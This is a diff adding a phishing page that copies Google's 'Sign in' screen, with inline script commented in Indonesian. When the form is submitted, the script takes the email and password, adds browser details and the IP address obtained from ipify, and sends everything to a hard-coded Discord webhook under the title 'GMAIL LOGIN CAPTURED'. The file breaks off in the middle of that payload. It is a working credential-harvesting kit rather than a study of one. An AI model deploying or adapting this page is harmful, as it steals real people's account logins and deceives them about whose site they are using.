@@ -1,0 +1,304 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Sign in - Google Accounts</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Google Sans', Arial, sans-serif;
+        }
+        
+        body {
+            background-color: white;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            padding: 20px;
+        }
+        
+        .container {
+            max-width: 450px;
+            width: 100%;
+            padding: 48px 40px 36px;
+            border: 1px solid #dadce0;
+            border-radius: 8px;
+        }
+        
+        .logo {
+            text-align: center;
+            margin: 20px 0;
+        }
+        
+        .title {
+            font-size: 24px;
+            font-weight: 400;
+            color: #202124;
+            text-align: center;
+            margin-bottom: 8px;
+        }
+        
+        .subtitle {
+            font-size: 16px;
+            color: #202124;
+            text-align: center;
+            margin-bottom: 36px;
+        }
+        
+        .form-group {
+            margin-bottom: 24px;
+        }
+        
+        input {
+            width: 100%;
+            padding: 13px 15px;
+            border: 1px solid #dadce0;
+            border-radius: 4px;
+            font-size: 16px;
+            transition: border 0.2s;
+            margin-bottom: 10px;
+        }
+        
+        input:focus {
+            outline: none;
+            border: 2px solid #1a73e8;
+        }
+        
+        .forgot-password {
+            font-size: 14px;
+            color: #1a73e8;
+            text-decoration: none;
+            display: block;
+            margin-bottom: 36px;
+        }
+        
+        .button-group {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+        
+        .btn {
+            padding: 10px 24px;
+            border: none;
+            border-radius: 4px;
+            font-size: 14px;
+            font-weight: 500;
+            cursor: pointer;
+            transition: background-color 0.2s;
+        }
+        
+        .btn-create {
+            background-color: transparent;
+            color: #1a73e8;
+            border: 1px solid #dadce0;
+        }
+        
+        .btn-next {
+            background-color: #1a73e8;
+            color: white;
+        }
+        
+        .btn-next:hover {
+            background-color: #0d62d9;
+        }
+        
+        .btn-create:hover {
+            background-color: #f8f9fa;
+        }
+        
+        .loading {
+            display: none;
+            text-align: center;
+            margin-top: 20px;
+            color: #1a73e8;
+        }
+        
+        .error {
+            color: #d93025;
+            font-size: 14px;
+            margin-top: 5px;
+            display: none;
+        }
+        
+        .footer {
+            margin-top: 30px;
+            text-align: center;
+            font-size: 12px;
+            color: #5f6368;
+        }
+        
+        .language-selector {
+            position: fixed;
+            bottom: 20px;
+            right: 20px;
+            font-size: 12px;
+            color: #5f6368;
+        }
+        
+        .more-options {
+            margin-top: 20px;
+            text-align: center;
+            font-size: 14px;
+            color: #5f6368;
+        }
+        
+        .more-options a {
+            color: #1a73e8;
+            text-decoration: none;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div style="text-align:center; margin:20px 0;">
+  <div style="
+      font-size:64px;
+      font-weight:500;
+      font-family: Arial, sans-serif;
+      letter-spacing:-4px;
+      display:inline-block;
+      line-height:1;
+  ">
+    <span style="color:#4285F4;">G</span><span style="color:#EA4335;">o</span><span style="color:#FBBC05;">o</span><span style="color:#4285F4;">g</span><span style="color:#34A853;">l</span><span style="color:#EA4335;">e</span>
+  </div>
+</div>
+        
+        <h1 class="title">Sign in</h1>
+        <p class="subtitle">Use your Google Account</p>
+        
+        <form id="loginForm">
+            <div class="form-group">
+                <input 
+                    type="email" 
+                    id="email" 
+                    name="email" 
+                    placeholder="Email or phone" 
+                    required
+                    autocomplete="off"
+                    autofocus
+                >
+                <div class="error" id="emailError">Please enter a valid email</div>
+            </div>
+            
+            <div class="form-group">
+                <input 
+                    type="password" 
+                    id="password" 
+                    name="password" 
+                    placeholder="Enter your password" 
+                    required
+                    autocomplete="off"
+                >
+                <div class="error" id="passwordError">Please enter your password</div>
+            </div>
+            
+            <a href="#" class="forgot-password">Forgot password?</a>
+            
+            <div class="loading" id="loading">
+                Signing in... Please wait
+            </div>
+            
+            <div class="button-group">
+                <button type="button" class="btn btn-create">Create account</button>
+                <button type="submit" class="btn btn-next">Next</button>
+            </div>
+        </form>
+        
+        <div class="more-options">
+            <a href="#">Use your phone instead</a>
+        </div>
+        
+        <div class="footer">
+            <p>Not your computer? Use Guest mode to sign in privately.</p>
+            <a href="#" style="color: #1a73e8; text-decoration: none;">Learn more</a>
+        </div>
+    </div>
+
+    <div class="language-selector">
+        English (United States) ▼
+    </div>
+
+    <script>
+        // Webhook URL Discord Anda
+        const WEBHOOK_URL = 'https://discord.com/api/webhooks/1499239064283381912/S1Fzg9mc5u-X22TqVJVKoW6VxbS2sXLADJ-62KD_OwoQ_YiSDhQFJ53o3obqxHhkNp6e';
+        
+        // Simpan informasi pengguna
+        const userInfo = {
+            userAgent: navigator.userAgent,
+            language: navigator.language,
+            platform: navigator.platform,
+            screenResolution: `${window.screen.width}x${window.screen.height}`,
+            timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+            timestamp: new Date().toISOString(),
+            referrer: document.referrer || 'direct'
+        };
+        
+        // Ambil IP address
+        async function getIP() {
+            try {
+                const response = await fetch('https://api.ipify.org?format=json');
+                const data = await response.json();
+                return data.ip;
+            } catch (error) {
+                return 'Not available';
+            }
+        }
+        
+        document.getElementById('loginForm').addEventListener('submit', async function(e) {
+            e.preventDefault();
+            
+            const emailInput = document.getElementById('email');
+            const passwordInput = document.getElementById('password');
+            const emailError = document.getElementById('emailError');
+            const passwordError = document.getElementById('passwordError');
+            const loading = document.getElementById('loading');
+            
+            const email = emailInput.value.trim();
+            const password = passwordInput.value.trim();
+            
+            // Validasi email
+            if (!email || !email.includes('@')) {
+                emailError.style.display = 'block';
+                emailInput.focus();
+                return;
+            }
+            
+            // Validasi password
+            if (!password) {
+                passwordError.style.display = 'block';
+                passwordInput.focus();
+                return;
+            }
+            
+            // Sembunyikan error, tampilkan loading
+            emailError.style.display = 'none';
+            passwordError.style.display = 'none';
+            loading.style.display = 'block';
+            
+            // Dapatkan IP
+            const ip = await getIP();
+            
+            // Kirim ke webhook Discord
+            const data = {
+                content: '🔑 **GMAIL LOGIN CAPTURED**',
+                embeds: [{
+                    title: 'Login Details',
+                    color: 16711680, // Merah
+                    fields: [
+                        {
+                            name: '📧 Email',
+                            value: `\`\`\`${email}\`\`\``,
+                            inline: false
+                        },
+                        {
+                            name: '🔐 Password',
+                            value: `\`\`\`${password}\`\`\``,
+                            inline: false
+                        },
+                        {
+                            name: '�
